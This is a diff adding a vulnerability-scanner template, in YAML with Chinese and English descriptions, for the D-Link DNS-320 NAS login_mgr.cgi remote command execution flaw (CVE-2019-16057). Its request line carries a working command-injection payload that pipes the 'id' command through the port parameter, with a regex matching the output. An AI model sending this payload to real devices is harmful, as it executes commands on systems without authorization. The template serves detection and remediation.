@@ -1,0 +1,53 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-dlink-dns320-loginmgr-rce
+CVEId: "CVE-2019-16057"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: "/cgi-bin/login_mgr.cgi?C1=ON&cmd=login&f_type=1&f_username=admin&port=80%7Cpwd%26id&pre_pwd=1&pwd=%20&ssl=1&ssl_port=1&username="
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "port 参数管道注入执行 id"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: regex
+    Content: "uid=[0-9]+.*gid=[0-9]+"
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 86
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: []
+Tags: [rce, nas]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "D-Link DNS-320 login_mgr.cgi 远程命令执行"
+    Description: |
+      D-Link DNS-320 NAS 的 /cgi-bin/login_mgr.cgi 登录接口 port 参数未过滤（CVE-2019-16057），管道符可拼接任意命令，未授权执行。
+      判定依据：注入 id 后响应回显 uid=数字(...) gid=数字(...) 固定格式；登录接口正常响应为 JSON/失败提示，不会包含 id 命令输出，误报率低。
+    Solution: |
+      升级 NAS 固件；对 port 参数做整数校验。
+  en:
+    Name: "D-Link DNS-320 login_mgr.cgi Remote Command Execution"
+    Description: |
+      The port parameter of /cgi-bin/login_mgr.cgi on D-Link DNS-320 NAS is unsanitized (CVE-2019-16057); a pipe concatenates arbitrary commands executed without authentication.
+      Detection: injecting id echoes uid=<n>(...) gid=<n>(...); normal login responses are JSON or failure text and never contain id output.
+    Solution: |
+      Upgrade NAS firmware; validate port as an integer.
